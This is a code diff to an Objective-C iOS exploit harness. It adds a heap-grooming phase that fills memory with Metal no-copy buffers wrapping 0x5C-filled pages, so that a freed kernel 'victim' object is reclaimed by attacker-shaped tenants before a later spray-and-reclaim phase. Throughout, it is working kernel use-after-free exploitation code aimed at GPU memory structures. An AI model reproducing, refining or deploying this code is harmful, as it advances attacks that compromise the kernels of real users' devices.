@@ -27,6 +27,8 @@
 #import <Foundation/Foundation.h>
 #import <stdarg.h>
 #import <dlfcn.h>
+extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *, mach_vm_size_t, int);
+#import <objc/message.h>
 #import <fcntl.h>
 #import <mach/mach.h>
 #import <pthread.h>
@@ -181,10 +183,46 @@ static void p136_bandit(const char *outcome) {
 
     /* the b1b2 engine, phase by phase */
     B1_B2_LabTest *lab = [B1_B2_LabTest sharedInstance];
+    NSMutableArray *fillers = [NSMutableArray array]; /* route C v7: held for the run */
     L(@"=== PHASE 1 map+latch (GVA binds to OUR pages) ===");
     NSString *l1 = [lab phase1_mapAndLatch];
     if (l1.length) L(l1.length > 4500 ? [@"[head/truncated]\n" stringByAppendingString:
                         [l1 substringToIndex:4500]] : l1);
+    /* ---- PHASE 1.5: the kernel-shaped pre-groom (Shape-1, route C v7) ----
+       N bytesNoCopy MTLBuffers — the victim's OWN family — created BEFORE
+       phase 2 drops the victim, so the freed zone has same-class tenants.
+       Knob: Documents/p136_fillers.txt (1..64, default 8). Held for the run. */
+    L(@"=== PHASE 1.5 filler pre-groom (kernel-shaped tenants) ===");
+    {
+        int nFill = 8;
+        NSString *kf = [[NSSearchPathForDirectoriesInDomains(
+            NSDocumentDirectory, NSUserDomainMask, YES) firstObject]
+            stringByAppendingPathComponent:@"p136_fillers.txt"];
+        int kv = [[[NSString stringWithContentsOfFile:kf encoding:NSUTF8StringEncoding error:nil]
+                   stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]] intValue];
+        if (kv > 0 && kv <= 64) nFill = kv;
+        id<MTLDevice> fdev = MTLCreateSystemDefaultDevice();
+        int fok = 0;
+        if (fdev) {
+            for (int i = 0; i < nFill; i++) {
+                mach_vm_address_t fp = 0;
+                if (mach_vm_allocate(mach_task_self(), &fp, 0x4000, VM_FLAGS_ANYWHERE) != 0) break;
+                memset((void *)fp, 0x5C, 0x4000);
+                id fb = [fdev newBufferWithBytesNoCopy:(void *)fp length:0x4000
+                                  options:MTLResourceStorageModeShared deallocator:nil];
+                void *fref = fb ? ((void *(*)(id, SEL))objc_msgSend)(
+                    fb, NSSelectorFromString(@"resourceRef")) : NULL;
+                if (fb && fref) {
+                    [fillers addObject:fb];
+                    fok++;
+                    if (i < 2) L([NSString stringWithFormat:@"filler[%d] ref=%p rid=0x%x held (0x5C-filled)",
+                                  i, fref, *(uint32_t *)((uint8_t *)fref + 0x30)]);
+                } else break;
+            }
+        }
+        L([NSString stringWithFormat:@"fillers held=%d/%d — their MDs sit in the zone phase 2 frees into "
+           @"(the Shape-1 fix; the stale UAT pages are 0x11-filled, the tenants 0x5C)", fok, nFill]);
+    }
     L(@"=== PHASE 2 unmap+spray (the reclaim precondition) ===");
     NSString *l2 = [lab phase2_unmapAndReclaim];
     if (l2.length) L(l2.length > 2500 ? [@"[head/truncated]\n" stringByAppendingString:
